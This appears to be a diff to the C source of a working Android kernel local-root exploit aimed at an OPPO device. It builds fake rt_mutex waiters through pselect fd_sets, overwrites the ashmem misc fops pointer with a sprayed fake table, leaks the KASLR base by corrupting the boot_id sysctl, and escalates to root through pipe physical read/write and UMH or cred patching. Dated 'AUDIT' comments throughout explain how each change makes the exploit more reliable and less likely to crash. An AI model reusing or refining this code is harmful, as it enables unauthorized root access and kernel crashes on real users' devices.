@@ -14,6 +14,7 @@ int pipe_stage_attempts;
 int cfi_dirty_seen;
 int cfi_last_step;
 int cfi_last_errno;
+int misc_fops_maybe_fake;
 int kaslr_done;
 int kaslr_step;
 uint64_t kaslr_fops_alias;
@@ -47,7 +48,21 @@ static int route_delay_usec(int attempt) {
   return delays[(attempt - 1) % count];
 }
 
+/* Max words in one fd_set (fd_set is FD_SETSIZE bits = 1024 bits = 16 words). */
+#define FDSET_MAX_WORDS ((int)(FD_SETSIZE / (8 * sizeof(unsigned long))))
+
 void fdset_put_word(fd_set *set, int word, uint64_t value) {
+  /*
+   * AUDIT L3 (2026-12-05): bounds check. `word` comes from
+   * global_word % words_per_set; with NFDS=320 it is at most 4, but a
+   * future NFDS change (or >1024) would write past the on-stack fd_set.
+   * Fail fast rather than corrupt the stack.
+   */
+  if (word < 0 || word >= FDSET_MAX_WORDS) {
+    pr_error("fdset_put_word out of range word=%d (max=%d) — NFDS too large\n",
+             word, FDSET_MAX_WORDS - 1);
+    return;
+  }
   unsigned long *bits = (unsigned long *)set;
   bits[word] = (unsigned long)value;
 }
@@ -57,7 +72,7 @@ uint64_t fdset_get_word(const fd_set *set, int word) {
   return bits[word];
 }
 
-void open_selected_fds(
+int open_selected_fds(
     fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd) {
   /*
    * BUGFIX (device audit): MUST bind selected fds to a blocking
@@ -66,20 +81,74 @@ void open_selected_fds(
    * PANIC_ON_OOPS. JoinChang uses read_fd for all selected bits.
    */
   (void)write_fd;
+  /*
+   * AUDIT M1 (2026-12-05): the waiter words are kernel pointers whose set
+   * bits spill across the fd range (the 0xffffff80.. high half alone sets
+   * fds ~38..63, ~103..127, ~167..191). dup2()ing over every set bit will
+   * CLOSE whatever lives at those numbers.
+   *
+   * Two-part fix:
+   *   - stdio (0..2) is never touched (losing stderr kills all diagnostics).
+   *   - the fds that pin critical kernel state (the reclaim_sv socketpair
+   *     whose skb holds the fake page) are relocated above
+   *     PSELECT_ROUTE_NFDS by prepare_kernel_page(), so they cannot appear
+   *     in the loop; if one ever does we refuse rather than corrupt it.
+   *
+   * Everything else MUST be dup2'd even if already open: an fd that is open
+   * but not readable would make pselect return immediately, which is exactly
+   * the panic mode this helper exists to prevent.
+   */
   int high_read = fcntl(read_fd, F_DUPFD, PSELECT_ROUTE_NFDS + 32);
   if (high_read < 0) {
-    pr_warning("pselect F_DUPFD read errno=%d\n", errno);
-    return;
+    /*
+     * AUDIT P-3 (round 4, 2026-12-12): was pr_error() -> exit(-1) inside the
+     * fake-fops window. Return 0 so do_pselect_fake_lock_route() can mark the
+     * state dirty and bail out to main.c's restore barrier.
+     */
+    pr_warning("pselect F_DUPFD read errno=%d — returning failure\n", errno);
+    fsync(STDERR_FILENO);
+    return 0;
   }
+  int bound = 0;
   for (int fd = 0; fd < PSELECT_ROUTE_NFDS; fd++) {
-    if (FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex)) {
-      dup2(high_read, fd);
+    if (!(FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex))) {
+      continue;
     }
+    if (fd <= STDERR_FILENO) {
+      /* A waiter word set a stdio bit; skip rather than destroy stderr.
+       * pselect still sees a valid fd there in practice (stdio is open). */
+      continue;
+    }
+    if (fd == high_read || fd == read_fd || fd == write_fd) {
+      continue;
+    }
+    if (dup2(high_read, fd) < 0) {
+      /*
+       * AUDIT P-3 (round 4): was pr_error() -> exit(-1) in the MIDDLE of the
+       * dup2 loop with hundreds of fds already rewritten. Returning 0 lets the
+       * caller bail out cleanly; the leaked high_read is closed below.
+       */
+      pr_warning("pselect dup2 fd=%d errno=%d — aborting fd bind\n", fd,
+                 errno);
+      fsync(STDERR_FILENO);
+      close(high_read);
+      return 0;
+    }
+    bound++;
   }
   close(high_read);
-  dup2(read_fd, PSELECT_ROUTE_NFDS - 1);
+  if (dup2(read_fd, PSELECT_ROUTE_NFDS - 1) < 0) {
+    /* AUDIT P-3 (round 4): was pr_error() -> exit(-1). */
+    pr_warning("pselect dup2 reserved fd errno=%d — returning failure\n",
+               errno);
+    fsync(STDERR_FILENO);
+    return 0;
+  }
   FD_SET(PSELECT_ROUTE_NFDS - 1, ex);
+  pr_info("pselect fd bind: bound %d set bits (block on read_fd)\n", bound);
+  return 1;
 }
+
 
 /* Place waiter qword at global word index across in/out/ex (JoinChang). */
 static int pselect_words_per_set(void) {
@@ -90,7 +159,7 @@ static int pselect_words_per_set(void) {
 static void pselect_put_global_word(fd_set *in, fd_set *out, fd_set *ex,
                                     int words_per_set, int global_word,
                                     uint64_t value) {
-  if (global_word < 0) {
+  if (global_word < 0 || words_per_set <= 0) {
     return;
   }
   int set_idx = global_word / words_per_set;
@@ -106,6 +175,15 @@ static void pselect_put_global_word(fd_set *in, fd_set *out, fd_set *ex,
       fdset_put_word(ex, word_idx, value);
       break;
     default:
+      /*
+       * AUDIT L2 (2026-12-05): silently dropping a waiter word breaks the
+       * rt_mutex_waiter layout and makes the kernel read garbage for
+       * wake_state/ww_ctx → wake path panic. This is a configuration
+       * error, not a runtime condition: fail fast.
+       */
+      pr_error("pselect cannot place waiter word %d/%d (NFDS too small: "
+               "words_per_set=%d, only 3 sets available)\n",
+               global_word, words_per_set * 3, words_per_set);
       break;
   }
 }
@@ -205,8 +283,18 @@ void do_pselect_fake_lock_route(void) {
   if (!page_base || !fake_lock || !fake_fops) {
     cfi_last_step = 30;
     cfi_last_errno = 0;
-    pr_error("pselect route missing kernel page base=%016zx lock=%016zx fops=%016zx\n",
-             page_base, fake_lock, fake_fops);
+    /*
+     * AUDIT P-6 (round 4, 2026-12-12): pr_error() here exits a WAITER THREAD's
+     * process. exit() is not thread-local — it tears down the whole exploit,
+     * including the main thread sitting in restore_real_fops_or_park(), and
+     * any fake work already linked into system_unbound_wq. This particular
+     * site is the benign one (page_base is NULL, so no destructive store was
+     * ever armed), but it must not exit regardless: report and return.
+     */
+    pr_warning("pselect route missing kernel page base=%016zx lock=%016zx "
+               "fops=%016zx — aborting route（不 exit）\n",
+               page_base, fake_lock, fake_fops);
+    fsync(STDERR_FILENO);
     return;
   }
 
@@ -216,11 +304,24 @@ void do_pselect_fake_lock_route(void) {
   int custom = pselect_custom_write_enabled();
   int max_attempts = custom ? 1 : PSELECT_CFI_ROUTE_ATTEMPTS;
   {
+    /*
+     * AUDIT C-2 (2026-12-05): on the custom path every attempt performs a
+     * DESTRUCTIVE *ashmem_misc.fops write. The "custom => 1 attempt"
+     * default above was silently overridden by GHOSTLOCK_FOPS_MAX_ATTEMPTS,
+     * which main.c sets to 24 on the live path — multiplying the dirty
+     * window. Make the custom cap a hard constraint (still overridable,
+     * but only deliberately and only within 1..3).
+     */
     char *ma = getenv("GHOSTLOCK_FOPS_MAX_ATTEMPTS");
     if (ma && ma[0]) {
       int v = (int)strtoul(ma, NULL, 0);
-      if (v >= 1 && v <= 24) {
+      int cap = custom ? 3 : 24;
+      if (v >= 1 && v <= cap) {
         max_attempts = v;
+      } else if (v > cap) {
+        pr_warning("GHOSTLOCK_FOPS_MAX_ATTEMPTS=%d clamped to %d%s\n", v, cap,
+                   custom ? " (custom = destructive write)" : "");
+        max_attempts = cap;
       }
     }
   }
@@ -239,15 +340,58 @@ void do_pselect_fake_lock_route(void) {
       if (!page_base || !fake_lock || !fake_fops) {
         cfi_last_step = 34;
         cfi_last_errno = errno;
-        pr_error("pselect retry page prepare failed attempt=%d base=%016zx "
-                 "lock=%016zx fops=%016zx\n",
-                 route_attempt, page_base, fake_lock, fake_fops);
+        /*
+         * AUDIT P-6 (round 4): on a retry the PREVIOUS iteration may already
+         * have performed the destructive store (route_signal==0 does not prove
+         * the kernel-side store did not land — see the comment at the miss
+         * handler below). Exiting here would abandon that state. Mark dirty and
+         * let main.c's restore barrier handle it.
+         */
+        pr_warning("pselect retry page prepare failed attempt=%d base=%016zx "
+                   "lock=%016zx fops=%016zx — marking dirty, caller restores\n",
+                   route_attempt, page_base, fake_lock, fake_fops);
+        fsync(STDERR_FILENO);
+        misc_fops_maybe_fake = 1;
+        cfi_dirty_seen = 1;
         break;
       }
     }
+    /*
+     * AUDIT C-1 (2026-12-05): re-arm the custom write mode AFTER the page
+     * has been (re)prepared. prepare_good_kernel_page() updates the global
+     * fake_fops (util.c:583) and frees the previous page via
+     * close_reclaim_sockets(), so arming before the re-prepare (the old
+     * code did it at the bottom of the loop, before `continue`) left
+     * pselect_custom_value pointing at a page that no longer exists →
+     * *ashmem_misc.fops became a dangling pointer → next ashmem open
+     * walked a freed table and panicked.
+     */
+    if (custom) {
+      set_pselect_write_mode(data_addr(ASHMEM_MISC_FOPS), fake_fops, 1);
+    }
 
     int pipefd[2];
-    SYSCHK(pipe(pipefd));
+    /*
+     * AUDIT P-6 (round 4, 2026-12-12): was SYSCHK(pipe(pipefd)) — an implicit
+     * pr_error() -> exit inside the dirty window, invisible to a grep for
+     * pr_error. On a retry iteration the previous store may have landed, so
+     * mark dirty and break rather than die.
+     */
+    if (pipe(pipefd) != 0) {
+      cfi_last_step = 35;
+      cfi_last_errno = errno;
+      pr_warning("pselect pipe() failed errno=%d attempt=%d — marking dirty, "
+                 "caller restores\n", errno, route_attempt);
+      fsync(STDERR_FILENO);
+      if (!custom) {
+        /* Non-custom path never armed the destructive store. */
+        misc_fops_maybe_fake = 0;
+      } else if (route_attempt > 1) {
+        misc_fops_maybe_fake = 1;
+        cfi_dirty_seen = 1;
+      }
+      break;
+    }
     /*
      * JoinChang: timerfd for custom-write (never-ready, blocks select);
      * pipe read-end for classic FOPS path.
@@ -265,14 +409,31 @@ void do_pselect_fake_lock_route(void) {
     }
     int high_read = fcntl(block_fd, F_DUPFD, PSELECT_ROUTE_NFDS + 16);
     if (high_read < 0) {
+      /*
+       * AUDIT M3 (2026-12-05): this used to be a pr_warning + return from
+       * the void helper, so the caller still ran pselect with a fd_set full
+       * of set bits for fds that do not exist → instant EBADF → scored as a
+       * normal "route miss" and burned the whole retry ladder. Fail the
+       * attempt loudly instead.
+       *
+       * AUDIT P-6 (round 4): "loudly" must not mean exit(-1) — we are inside
+       * the dirty window and the waiter thread's exit() would kill the whole
+       * process, including main.c's restore barrier.
+       */
       cfi_last_step = 31;
       cfi_last_errno = errno;
-      pr_error("pselect F_DUPFD read errno=%d\n", errno);
+      pr_warning("pselect F_DUPFD read errno=%d attempt=%d — failing this "
+                 "attempt\n", errno, route_attempt);
+      fsync(STDERR_FILENO);
       if (own_block) {
         close(block_fd);
       }
       close(pipefd[0]);
       close(pipefd[1]);
+      if (custom && route_attempt > 1) {
+        misc_fops_maybe_fake = 1;
+        cfi_dirty_seen = 1;
+      }
       break;
     }
 
@@ -280,7 +441,31 @@ void do_pselect_fake_lock_route(void) {
     fd_set out;
     fd_set ex;
     prepare_pselect_fdsets(&in, &out, &ex);
-    open_selected_fds(&in, &out, &ex, high_read, pipefd[1]);
+    if (!open_selected_fds(&in, &out, &ex, high_read, pipefd[1])) {
+      cfi_last_step = 31;
+      cfi_last_errno = errno;
+      /*
+       * AUDIT P-3/P-6 (round 4, 2026-12-12): was pr_error() -> exit(-1).
+       * Before this round this branch did not even exist in the binary: the
+       * callee's own pr_error()s made "open_selected_fds never returns 0"
+       * provable, and clang deleted the whole check. Now that the callee
+       * returns 0 honestly, this handler is live again — and it must not exit.
+       */
+      pr_warning("pselect fd set bind failed errno=%d attempt=%d — failing "
+                 "this attempt\n", errno, route_attempt);
+      fsync(STDERR_FILENO);
+      close(high_read);
+      if (own_block) {
+        close(block_fd);
+      }
+      close(pipefd[0]);
+      close(pipefd[1]);
+      if (custom && route_attempt > 1) {
+        misc_fops_maybe_fake = 1;
+        cfi_dirty_seen = 1;
+      }
+      break;
+    }
     pr_info("pselect route setup custom=%d page=%016zx page_lock=%016zx "
             "stack_lock=%016zx w0=%016zx task=%016zx parent=%016zx right=%016zx "
             "kaslr_done=%d kaslr_base=%016zx\n",
@@ -343,6 +528,27 @@ void do_pselect_fake_lock_route(void) {
       saved_errno = errno;
     }
     atomic_store(&punch_consume_go, 0);
+    /*
+     * AUDIT C-3 (2026-12-05): wait for the consumer to actually finish its
+     * sched_setattr() before reading the counters or touching the page.
+     * consumer_calls is bumped BEFORE the syscall and consumer_success
+     * AFTER it returns (main.c:105/118), so without this wait there is a
+     * window where the write has already landed but success is still 0 →
+     * routed as a miss → the retry re-sprays and frees the page while the
+     * consumer is still walking fake_task/fake_lock inside it → panic.
+     */
+    for (int w = 0; w < 2000; w++) {
+      if (!atomic_load(&punch_consume_active)) {
+        break;
+      }
+      usleep(1000);
+    }
+    if (atomic_load(&punch_consume_active)) {
+      pr_warning("pselect consumer still active after 2s wait; not "
+                 "re-preparing page\n");
+      fsync(STDERR_FILENO);
+      break;
+    }
     calls = atomic_load(&consumer_calls);
     success = atomic_load(&consumer_success);
     pr_info("pselect RETURN attempt=%d ret=%d errno=%d calls=%d success=%d "
@@ -390,17 +596,51 @@ void do_pselect_fake_lock_route(void) {
     /*
      * route_signal == 0 (pselect returned without consumer write — run75
      * style miss): refresh the FOPS payload page and retry instead of
-     * giving up. The next loop iteration re-prepares the page, so also
-     * re-arm the custom write mode against the NEW fake_fops value.
+     * giving up.
+     *
+     * AUDIT C-1 (2026-12-05): the re-arm now happens at the TOP of the next
+     * iteration, after prepare_good_kernel_page() has produced the new
+     * fake_fops. Arming here (against the old, about-to-be-freed page) was
+     * the bug.
      */
     if (!route_signal) {
+      /*
+       * AUDIT C-1/C-3 (2026-12-05): a miss may still have installed the
+       * fake fops — the store is performed by the kernel inside the PI walk,
+       * and sched_setattr can return non-zero after doing it. We cannot
+       * restore from here (this routine has no arb-write fd), so refuse to
+       * respray: replacing/freeing the page now would leave *misc.fops
+       * dangling and the next open("/dev/ashmem") would walk a freed table.
+       * main.c restores the real table (misc_fops_maybe_fake) before it
+       * exits, and try_cfi_stage() verifies it.
+       */
+      if (custom) {
+        /*
+         * AUDIT C-1 (round 2, 2026-12-05): this used to be
+         *   pr_error("...NOT respraying..."); fsync(); misc_fops_maybe_fake = 1;
+         * pr_error() is `printf + exit(-1)`, so the flag assignment, the dirty
+         * marker and the break were ALL dead code: the process exited with
+         * *ashmem_misc.fops possibly still pointing at the sprayed page, which
+         * is the exact dangling-fops panic C-1 was raised to prevent.
+         *
+         * Correct order: RECORD the state first, then return to the caller so
+         * it can restore the real table with its arb-write fd (main.c). Only
+         * after that restore fails do we park (main.c's helper does that).
+         */
+        misc_fops_maybe_fake = 1;
+        cfi_dirty_seen = 1;
+        cfi_last_step = 36;
+        pr_warning("pselect miss on the destructive custom path attempt=%d/%d "
+                   "ret=%d errno=%d calls=%d success=%d — NOT respraying; "
+                   "caller must restore *ashmem_misc.fops\n",
+                   route_attempt, max_attempts, ret, saved_errno, calls, success);
+        fsync(STDERR_FILENO);
+        break;
+      }
       pr_info("pselect route miss attempt=%d/%d ret=%d errno=%d calls=%d "
               "success=%d; refreshing FOPS page\n",
               route_attempt, max_attempts, ret, saved_errno, calls, success);
       fsync(STDERR_FILENO);
-      if (custom) {
-        set_pselect_write_mode(data_addr(ASHMEM_MISC_FOPS), fake_fops, 1);
-      }
       continue;
     }
     pr_info("pselect cfi miss attempt=%d/%d step=%d errno=%d; refreshing FOPS page\n",
@@ -422,6 +662,15 @@ int repair_fake_fops_llseek(int fd) {
          after == llseek;
 }
 
+/*
+ * Offset of show_fdinfo inside the REAL ashmem_fops table, as resolved by
+ * leak_kernel_base(). OPPO's table has it at 0xd8 (target.h); some trees use
+ * 0xd0. refresh_fake_fops_text() must fill the same slot the real table uses,
+ * otherwise the fake table has a NULL slot where the kernel will call through
+ * (AUDIT L1, 2026-12-05).
+ */
+static size_t fops_show_fdinfo_off = FOPS_SHOW_FDINFO_OFF;
+
 int refresh_fake_fops_text(int fd) {
   struct fops_slot {
     size_t off;
@@ -435,7 +684,6 @@ int refresh_fake_fops_text(int fd) {
     {FOPS_OPEN_OFF, text_addr(ASHMEM_OPEN)},
     {FOPS_RELEASE_OFF, text_addr(ASHMEM_RELEASE)},
     {FOPS_SPLICE_READ_OFF, text_addr(COPY_SPLICE_READ)},
-    {FOPS_SHOW_FDINFO_OFF, text_addr(ASHMEM_SHOW_FDINFO)},
   };
 
   for (size_t i = 0; i < sizeof(slots) / sizeof(slots[0]); i++) {
@@ -443,6 +691,15 @@ int refresh_fake_fops_text(int fd) {
     if (kernel_write_data(fd, target, &slots[i].value,
         sizeof(slots[i].value)) !=
         (ssize_t)sizeof(slots[i].value)) {
+      return 0;
+    }
+  }
+  /* Fill show_fdinfo at whichever offset the real table actually uses. */
+  {
+    uint64_t show = text_addr(ASHMEM_SHOW_FDINFO);
+    uintptr_t target = fake_fops + fops_show_fdinfo_off;
+    if (kernel_write_data(fd, target, &show, sizeof(show)) !=
+        (ssize_t)sizeof(show)) {
       return 0;
     }
   }
@@ -457,15 +714,31 @@ int leak_kernel_base(int fd) {
   kaslr_release_ptr = kernel_read64(fd, kaslr_fops_alias + FOPS_RELEASE_OFF);
   kaslr_show_fdinfo_ptr =
     kernel_read64(fd, kaslr_fops_alias + FOPS_SHOW_FDINFO_OFF);
-  /* OPPO uses show@0xd0; some trees use 0xd8 — probe alt if primary is 0. */
+  /*
+   * AUDIT L1 (2026-12-05): FOPS_SHOW_FDINFO_OFF is 0xd8 (target.h). The old
+   * "alt" probe re-read 0xd8 — the exact same address — so it could never
+   * find the 0xd0 layout the comment describes. Probe 0xd0 instead and log
+   * which offset actually resolved.
+   */
+  int show_off_used = FOPS_SHOW_FDINFO_OFF;
   if (!kaslr_show_fdinfo_ptr) {
-    uint64_t alt =
-        kernel_read64(fd, kaslr_fops_alias + 0xd8);
+    uint64_t alt = kernel_read64(fd, kaslr_fops_alias + 0xd0);
     if (is_kernel_ptr(alt)) {
-      pr_info("leak_kb show@0xd0=0; using show@0xd8=%016llx\n",
-              (unsigned long long)alt);
+      pr_info("leak_kb show@0x%x=0; using show@0xd0=%016llx\n",
+              FOPS_SHOW_FDINFO_OFF, (unsigned long long)alt);
       kaslr_show_fdinfo_ptr = alt;
+      show_off_used = 0xd0;
     }
+  }
+  /*
+   * Publish the resolved offset so refresh_fake_fops_text() fills the same
+   * slot the real table uses (AUDIT L1).
+   */
+  if (show_off_used != (int)fops_show_fdinfo_off) {
+    pr_info("leak_kb: fake fops show_fdinfo slot moved 0x%zx -> 0x%x\n",
+            fops_show_fdinfo_off, show_off_used);
+    fsync(STDERR_FILENO);
+    fops_show_fdinfo_off = (size_t)show_off_used;
   }
 
   pr_info("leak_kb open=%016llx ioctl=%016llx mmap=%016llx release=%016llx "
@@ -630,10 +903,55 @@ int restore_slide_boot_id(int fd) {
    *      renders the true boot UUID again.
    *   2) kimage+0x2102698 ← 0 (loggers[1] = NULL, the registered-logger
    *      free state; NULL is handled safely by nfnetlink lookups). */
-  if (kaslr_done) {
-    const uintptr_t render_slot = kaslr_base + SLIDE_BOOTID_DATA_OFF;
-    const uintptr_t sysctl_bootid = kaslr_base + SLIDE_SYSCTL_BOOTID_OFF;
-    const uintptr_t loggers1 = kaslr_base + SLIDE_LOGGERS_0_1_OFF;
+  /*
+   * AUDIT A-4b (round 21, 2026-12-12): the block above used to be gated on
+   * kaslr_done, i.e. the repair only ran when the SLIDE SUCCEEDED. That is
+   * exactly backwards for the failure mode that caused the 2026-12-12
+   * incident: slide DEGRADES the boot_id on every attempt (the consumer lands
+   * the destructive store before the leak is validated) but only sets
+   * kaslr_done once it also extracts a good pointer. So a slide whose leak is
+   * rejected — captured on-device as
+   *
+   *     slide IMMEDIATE boot_id value=[00000000-0000-0000-e894-222a80ffffff]
+   *     slide bad leaked pointer=0000000000000000 (boot_id not overwritten)
+   *     slide attempt 1 failed n=0 status=256 exit=1
+   *
+   * leaves /proc polluted with kaslr_done == 0, and the old code then skipped
+   * the repair entirely. Every later app start crashes until reboot.
+   *
+   * The repair does NOT actually need KASLR. All three slots are reachable
+   * through the P0 physmap alias, which is a COMPILE-TIME constant
+   * (P0_DATA_ALIAS_CONST): the alias of a kernel-image address depends only on
+   * that address's offset from KIMAGE_TEXT_BASE, not on the randomized base.
+   * Cross-checked against the incident log, every address matches exactly:
+   *     render_slot   ffffff802a2294e8 == P0 alias of 0x22294e8
+   *     loggers1      ffffff802a102698 == P0 alias of 0x2102698
+   *     sysctl_bootid ffffff802a36a0d8 == P0 alias of 0x236a0d8
+   *
+   * So: use kaslr_base when it is known (canonical mapping, cheapest), and the
+   * P0 alias otherwise. Both name the same physical bytes.
+   */
+  {
+    /*
+     * common.h already defines the physmap aliases (SLIDE_BOOTID_DATA,
+     * SLIDE_SYSCTL_BOOTID, SLIDE_LOGGERS_0_1) — use them instead of spelling
+     * out p0_data_alias(..._IMAGE), so this site cannot drift from the macros
+     * the slide stage itself uses.
+     */
+    const uintptr_t render_slot = kaslr_done
+        ? (kaslr_base + SLIDE_BOOTID_DATA_OFF)
+        : (uintptr_t)SLIDE_BOOTID_DATA;
+    const uintptr_t sysctl_bootid = kaslr_done
+        ? (kaslr_base + SLIDE_SYSCTL_BOOTID_OFF)
+        : (uintptr_t)SLIDE_SYSCTL_BOOTID;
+    const uintptr_t loggers1 = kaslr_done
+        ? (kaslr_base + SLIDE_LOGGERS_0_1_OFF)
+        : (uintptr_t)SLIDE_LOGGERS_0_1;
+    pr_info("slide boot_id repair path=%s render_slot=%016zx loggers1=%016zx "
+            "sysctl_bootid=%016zx\n",
+            kaslr_done ? "kaslr" : "p0-alias", (size_t)render_slot,
+            (size_t)loggers1, (size_t)sysctl_bootid);
+    fsync(STDERR_FILENO);
 
     uint64_t cur_render = 0;
     uint64_t cur_l1 = 0;
@@ -710,7 +1028,14 @@ int install_child_root(int fd) {
   int pipe_ok = install_pipe_physrw(fd);
   fsync(STDERR_FILENO);
   if (!pipe_ok) {
-    pr_error("【失败 5/7 pipe物理读写】安装失败\n");
+    /*
+     * AUDIT C-3 (round 2, 2026-12-05): pr_error() here exited the process from
+     * inside try_cfi_stage, i.e. with *ashmem_misc.fops still == fake_fops, and
+     * it also made the PIPE_MAX_ATTEMPTS retry ladder unreachable. Return 0 so
+     * the caller retries / falls through to the verified restore.
+     */
+    pr_warning("【失败 5/7 pipe物理读写】安装失败 — 返回给调用方重试/恢复\n");
+    fsync(STDERR_FILENO);
     return 0;
   }
   pr_success("【5/7 pipe物理读写】成功\n");
@@ -755,7 +1080,14 @@ int install_child_root(int fd) {
     if (noumh && noumh[0] == '1') {
       pr_warning("【7/7 获取ROOT】跳过，改用备用方式\n");
     } else {
-      pr_error("【失败 7/7 获取ROOT】注入失败，回退 cred patch\n");
+      /*
+       * AUDIT C-3 (round 2, 2026-12-05): pr_error() here (exit -1) made the
+       * "回退 cred patch" fallback below unreachable — the message lied — and
+       * it exited from inside try_cfi_stage with the fake fops table installed.
+       * Warn and actually fall through to install_android_root().
+       */
+      pr_warning("【失败 7/7 获取ROOT】UMH 注入失败，回退 cred patch\n");
+      fsync(STDERR_FILENO);
     }
     fsync(STDERR_FILENO);
   }
@@ -769,16 +1101,42 @@ int try_cfi_stage(void) {
    * buffered stderr. */
   pr_success("【4/7 CFI验证】开始\n");
   fsync(STDERR_FILENO);
-  int fd = open_ashmem_device();
+  /*
+   * AUDIT C-4 (2026-12-05): we ONLY reach here because the PI walk already
+   * installed *ashmem_misc.fops = fake_fops. If we cannot open the ashmem
+   * device we have no configfs write primitive, so the fake table cannot be
+   * restored from here. Retry the open (it is transiently flaky under memory
+   * pressure) and, if it still fails, mark the stage dirty so the caller
+   * must NOT respray/replace the page the live fops pointer refers to.
+   */
+  int fd = -1;
+  for (int i = 0; i < 50; i++) {
+    fd = open_ashmem_device();
+    if (fd >= 0) {
+      break;
+    }
+    usleep(100000);
+  }
   pr_info("cfi step1: open ret=%d errno=%d\n", fd, fd < 0 ? errno : 0);
   fsync(STDERR_FILENO);
   int dirty = 0;
-  int can_read_back = 0;
 
   if (fd < 0) {
     cfi_last_step = 11;
     cfi_last_errno = errno;
-    return 0;
+    /*
+     * No arb-write fd => we cannot restore *ashmem_misc.fops, and the PI walk
+     * already installed it. AUDIT C-3 (round 2, 2026-12-05): this used to call
+     * pr_error() (exit) right here, so the dirty flag it set was pointless and
+     * the process died leaving the kernel with a dangling table. Park instead.
+     */
+    cfi_dirty_seen = 1;
+    pr_warning("cfi: cannot open ashmem to restore fake fops (%d tries) — "
+               "page must not be resprayed\n", 50);
+    fsync(STDERR_FILENO);
+    park_forever("cannot open /dev/ashmem to restore *ashmem_misc.fops after "
+                 "the PI walk installed the fake table.");
+    return 0; /* unreachable */
   }
 
   uintptr_t misc_fops = data_addr(ASHMEM_MISC_FOPS);
@@ -791,7 +1149,21 @@ int try_cfi_stage(void) {
           "parent=%016zx right=%016zx\n",
           pre_rb, (unsigned long long)pre_fops, fake_fops, misc_fops,
           fake_parent, fake_right);
-  if (pre_rb != (ssize_t)sizeof(pre_fops) || pre_fops != fake_fops) {
+  if (pre_rb != (ssize_t)sizeof(pre_fops)) {
+    /*
+     * AUDIT C-5 (2026-12-05): a failed READ does not mean the hijack is
+     * absent — the previous stage already wrote it. Treat "cannot verify"
+     * as dirty so the fail path still attempts a restore.
+     */
+    fops_before = pre_fops;
+    cfi_last_step = 4;
+    cfi_last_errno = errno;
+    dirty = 1;
+    cfi_dirty_seen = 1;
+    goto fail;
+  }
+  if (pre_fops != fake_fops) {
+    /* Genuinely not hijacked: nothing to restore, respray is safe. */
     fops_before = pre_fops;
     cfi_last_step = 4;
     cfi_last_errno = errno;
@@ -815,7 +1187,6 @@ int try_cfi_stage(void) {
     cfi_last_errno = errno;
     goto fail;
   }
-  can_read_back = 1;
 
   char readback[sizeof(payload)];
   memset(readback, 0, sizeof(readback));
@@ -882,10 +1253,18 @@ int try_cfi_stage(void) {
   }
 
   if (!installed) {
+    /*
+     * AUDIT C-3 (round 2, 2026-12-05): pr_error() here (exit -1) made the
+     * `goto fail` below dead code, so the pipe/root-stage failure — the single
+     * most likely failure — skipped the verified restore in the fail: block and
+     * exited with *misc.fops still pointing at the sprayed page.
+     * Warn and fall through so fail: can do its job.
+     */
     cfi_last_step = 8;
     cfi_last_errno = errno;
-    pr_error("cfi: pipe/root stage failed after %d attempts\n",
-             pipe_stage_attempts);
+    pr_warning("cfi: pipe/root stage failed after %d attempts — restoring "
+               "*ashmem_misc.fops via the fail path\n", pipe_stage_attempts);
+    fsync(STDERR_FILENO);
     goto fail;
   }
 
@@ -919,6 +1298,7 @@ int try_cfi_stage(void) {
     cfi_last_errno = 0;
     pr_success("【4/7 CFI验证】成功\n");
     atomic_store(&cfi_stage_done, 1);
+    misc_fops_maybe_fake = 0; /* verified + restored */
     return 1;
   }
   cfi_last_step = 7;
@@ -926,18 +1306,94 @@ int try_cfi_stage(void) {
   return 0;
 
 fail:
+  /*
+   * AUDIT A-4 (round 21, 2026-12-12): the slide stage overwrites the boot_id
+   * sysctl render slot during pselect — that is how the KASLR leak works — so
+   * /proc/sys/kernel/random/boot_id is already polluted the moment the hijack
+   * lands. The repair used to live ONLY on the success path (the
+   * restore_slide_boot_id() call above, just before leak_kernel_base()), so
+   * EVERY `goto fail` skipped it. That is the 2026-12-12 on-device incident:
+   * the slide route never reached the success path, the repair never ran, and
+   * boot_id stayed full of kernel-pointer bytes
+   * (00000000-0000-0000-e894-222a80ffffff) — every newly forked process
+   * crashes until the device is rebooted.
+   *
+   * Repair it HERE too, and specifically BEFORE any park_forever() below, so
+   * that even the "both fops encodings failed, the kernel is still pointing at
+   * our page" branch leaves a clean boot_id behind. A reboot would also fix
+   * boot_id, but we must not depend on the operator actually rebooting.
+   *
+   * Deliberately NON-FATAL: a failed repair must not change the control flow.
+   * A polluted boot_id is bad, a half-restored fops table is fatal, so the
+   * fops restore below always runs and owns the restore/park decision (no
+   * goto here on purpose). Placing the call first is safe for the write
+   * primitive: configfs_write_once() operates through THIS already-open fd
+   * (f_op was captured at open time), it does not depend on
+   * *ashmem_misc.fops still being hijacked, and both writes (loggers[1] and
+   * the render slot) are plain 8-byte stores. If the repair cannot confirm,
+   * restore_slide_boot_id() simply returns 0 — it never exits, and it re-reads
+   * /proc first, so repeat calls (e.g. after the success-path call above)
+   * are idempotent no-ops.
+   *
+   * fd is guaranteed valid here: every `goto fail` sits after the `fd < 0`
+   * park at the top of this function.
+   */
+  if (!restore_slide_boot_id(fd)) {
+    pr_warning("cfi fail: boot_id repair did not confirm (non-fatal); "
+               "device may need a reboot for apps to launch cleanly\n");
+    fsync(STDERR_FILENO);
+  }
+
   if (dirty) {
     uint64_t original_fops_fail = p0_data_alias(ASHMEM_FOPS);
     if (kaslr_done) {
       original_fops_fail = canon_addr(ASHMEM_FOPS);
     }
-    configfs_write_once(
+    /*
+     * AUDIT C-4/C-5 (2026-12-05): verify the restore actually landed. A
+     * silently failed restore leaves the kernel pointing *misc.fops at our
+     * page; once the process exits that page is recycled and every later
+     * open("/dev/ashmem") walks a dangling table → PANIC_ON_OOPS.
+     */
+    ssize_t rw = configfs_write_once(
         fd, misc_fops, &original_fops_fail, sizeof(original_fops_fail));
-    if (can_read_back) {
-      uint64_t after_fail = 0;
-      if (configfs_read_once(fd, misc_fops, &after_fail, sizeof(after_fail)) ==
-          (ssize_t)sizeof(after_fail)) {
-        fops_after = after_fail;
+    uint64_t after_fail = 0;
+    ssize_t rr =
+        configfs_read_once(fd, misc_fops, &after_fail, sizeof(after_fail));
+    if (rr == (ssize_t)sizeof(after_fail)) {
+      fops_after = after_fail;
+    }
+    if (rw != (ssize_t)sizeof(original_fops_fail) ||
+        rr != (ssize_t)sizeof(after_fail) ||
+        after_fail != original_fops_fail) {
+      /* Retry once with the other encoding (p0 alias vs canonical). */
